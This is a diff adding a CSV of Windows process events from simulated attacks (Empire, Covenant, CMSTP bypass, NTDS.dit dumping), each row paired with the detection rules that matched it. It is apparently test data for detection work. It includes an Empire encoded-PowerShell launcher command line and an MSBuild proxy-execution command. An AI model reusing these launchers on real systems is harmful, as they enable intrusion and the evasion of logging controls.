@@ -1,0 +1,48 @@
+rec,title,img,par,cmdline,rules
+SDWIN-190518184306_0,Empire Elevated WMI Eventing,svchost.exe,,,
+SDWIN-190518184306_0,Empire Elevated WMI Eventing,winlogon.exe,,,
+SDWIN-190518211052_0,Empire Invoke DCOM ShellWindows,update.exe,explorer.exe,"""C:\Users\sbeavers\AppData\Local\Microsoft\Teams\Update.exe"" --processStart ""Teams.exe"" --process-start-args ""--system-initiated""",
+SDWIN-190518211052_0,Empire Invoke DCOM ShellWindows,cmd.exe,explorer.exe,"""C:\Windows\System32\cmd.exe"" /c %%COMSPEC%% /C start /b C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBlAHIAUwBpAE8ATgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBpAG8AbgAuAE0AQQBqAE8AcgAgAC0ARwBlACAAMwApAHsAJAA2AEMAZQAwAD0AWwBSAEUARgBdAC4AQQBTAFMARQBtAGIAbAB5AC4ARwBlAFQAVAB5AHAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgBhAGcAZQBtAGUAbgB0AC4AQQB1AHQAbwBtAGEAdABpAG8AbgAuAFUAdABpAGwAcwAnACkALgAiAEcARQBUAEYAaQBlAGAATABEACIAKAAnAGMAYQBjAGgAZQBkAEcAcgBvAHUAcABQAG8AbABpAGMA",Cmd Launched with Hidden Start Flags to Suspicious Targets; HackTool - Empire PowerShell Launch Parameters
+SDWIN-190518211052_0,Empire Invoke DCOM ShellWindows,conhost.exe,cmd.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,
+SDWIN-190518211456_0,Empire Invoke PSRemoting,powershell.exe,,,Potential Remote PowerShell Session Initiated
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,powershell.exe,,,
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,cmd.exe,wmiprvse.exe,cmd.exe /c C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Windows\Tasks\pshell.xml,Suspicious High IntegrityLevel Conhost Legacy Option; WmiPrvSE Spawned A Process
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,conhost.exe,cmd.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,csc.exe,msbuild.exe,"""C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe"" /noconfig /fullpaths @""C:\Users\pgustavo\AppData\Local\Temp\tfmbbev2\tfmbbev2.cmdline""",Dynamic .NET Compilation Via Csc.EXE
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,cvtres.exe,csc.exe,"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 ""/OUT:C:\Users\pgustavo\AppData\Local\Temp\RESB2E0.tmp"" ""c:\Users\pgustavo\AppData\Local\Temp\tfmbbev2\CSC8D687190B6D64C029E57E486E78A8A2D.TMP""",
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,csc.exe,msbuild.exe,"""C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe"" /noconfig /fullpaths @""C:\Users\pgustavo\AppData\Local\Temp\qu22daba\qu22daba.cmdline""",Dynamic .NET Compilation Via Csc.EXE
+SDWIN-190518213907_0,Empire Invoke Execute MSBuild,cvtres.exe,csc.exe,"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 ""/OUT:C:\Users\pgustavo\AppData\Local\Temp\RESB580.tmp"" ""c:\Users\pgustavo\AppData\Local\Temp\qu22daba\CSC594D868F2D264A5093E01373B69913B.TMP""",
+SDWIN-200921175806_0,Empire Elevated Scheduled Tasks,taskhostw.exe,,,
+SDWIN-200921175806_0,Empire Elevated Scheduled Tasks,ngentask.exe,ngentask.exe,"""C:\Windows\Microsoft.NET\Framework64\v4.0.30319\NGenTask.exe"" /StopEvent:1356",
+SDWIN-200921175806_0,Empire Elevated Scheduled Tasks,conhost.exe,ngentask.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,
+SDWIN-200921175806_0,Empire Elevated Scheduled Tasks,conhost.exe,ngentask.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,wlrmdr.exe,winlogon.exe, -c -s 0 -f 0 -t Empty -m Empty -a 0 -u Empty,
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,runtimebroker.exe,svchost.exe,C:\Windows\System32\RuntimeBroker.exe -Embedding,
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,verclsid.exe,runtimebroker.exe,"""C:\windows\system32\verclsid.exe"" /S /C {9E175B8B-F52A-11D8-B9A5-505054503030} /I {0C733A8A-2A1C-11CE-ADE5-00AA0044773D} /X 0x401",
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,onedrivesetup.exe,explorer.exe,"""C:\Windows\SysWOW64\OneDriveSetup.exe"" /thfirstsetup",
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,onedrivesetup.exe,onedrivesetup.exe,C:\Windows\SysWOW64\OneDriveSetup.exe /thfirstsetup  /peruser  /childprocess ,
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,filesyncconfig.exe,onedrivesetup.exe,"""C:\Users\wardog\AppData\Local\Microsoft\OneDrive\19.002.0107.0005\FileSyncConfig.exe"" ",
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,onedrive.exe,onedrivesetup.exe, /setautostart /background,
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,iexplore.exe,svchost.exe,"""C:\Program Files\Internet Explorer\iexplore.exe"" -Embedding",Potential System DLL Sideloading From Non System Locations; Remote Thread Creation By Uncommon Source Image; Uncommon Process Access Rights For Target Image; Potential DCOM InternetExplorer.Application DLL Hijack - Image Load
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,notepad.exe,iexplore.exe,c:\windows\system32\notepad.exe,Network Connection Initiated Via Notepad.EXE
+SDWIN-201009183000_0,Covenant Remote DCOM Iertutil DLL Hijacking,iexplore.exe,iexplore.exe,"""C:\Program Files (x86)\Internet Explorer\IEXPLORE.EXE"" SCODEF:9428 CREDAT:17410 /prefetch:2",
+SDWIN-201022015432_0,CMSTP Proxy Execution,cmd.exe,dllhost.exe,c:\windows\system32\cmd.exe,Suspicious High IntegrityLevel Conhost Legacy Option; UAC Bypass via ICMLuaUtil; CMSTP UAC Bypass via COM Object Access; Unusual Parent Process For Cmd.EXE; Local Accounts Discovery
+SDWIN-201022015432_0,CMSTP Proxy Execution,conhost.exe,cmd.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-201022015432_0,CMSTP Proxy Execution,whoami.exe,cmd.exe,whoami,Local Accounts Discovery
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,wsmprovhost.exe,svchost.exe,C:\windows\system32\wsmprovhost.exe -Embedding,Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Suspicious WSMAN Provider Image Loads; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,wsmprovhost.exe,svchost.exe,C:\windows\system32\wsmprovhost.exe -Embedding,Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Suspicious WSMAN Provider Image Loads; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,wsmprovhost.exe,svchost.exe,C:\windows\system32\wsmprovhost.exe -Embedding,Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Suspicious WSMAN Provider Image Loads; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,powershell.exe,wsmprovhost.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe""",Suspicious High IntegrityLevel Conhost Legacy Option; Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Modification of IE Registry Settings; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,conhost.exe,powershell.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,powershell.exe,wsmprovhost.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe""",Suspicious High IntegrityLevel Conhost Legacy Option; Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Modification of IE Registry Settings; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,conhost.exe,powershell.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,powershell.exe,wsmprovhost.exe,"""C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe""",Suspicious High IntegrityLevel Conhost Legacy Option; Suspicious Processes Spawned by WinRM; Remote PowerShell Session Host Process (WinRM); New PowerShell Instance Created; Modification of IE Registry Settings; Non Interactive PowerShell Process Spawned
+SDWIN-201022042947_0,PurpleSharp Active Directory Playbook I,conhost.exe,powershell.exe,\??\C:\windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-220708104300_2,Stopping Event Log Service after Stopping Depending Services,musnotification.exe,,,
+SDWIN-220708104300_2,Stopping Event Log Service after Stopping Depending Services,devicecensus.exe,devicecensus.exe,C:\Windows\system32\devicecensus.exe UserCxt,
+SDWIN-230718150800_0,Dumping NTDS.dit from Volume Shadow Copy,explorer.exe,,,
+SDWIN-230718150800_0,Dumping NTDS.dit from Volume Shadow Copy,conhost.exe,cmd.exe,\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-230718151900_0,Dumping NTDS.dit using NTDSutil,explorer.exe,,,
+SDWIN-230718151900_0,Dumping NTDS.dit using NTDSutil,conhost.exe,cmd.exe,\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1,Suspicious High IntegrityLevel Conhost Legacy Option
+SDWIN-230720004300_0,Dumping NTDS.dit using NinjaCopy,explorer.exe,,,
+SDWIN-230720004300_0,Dumping NTDS.dit using NinjaCopy,werfault.exe,launcher.exe,C:\Windows\system32\WerFault.exe -u -p 5728 -s 112,
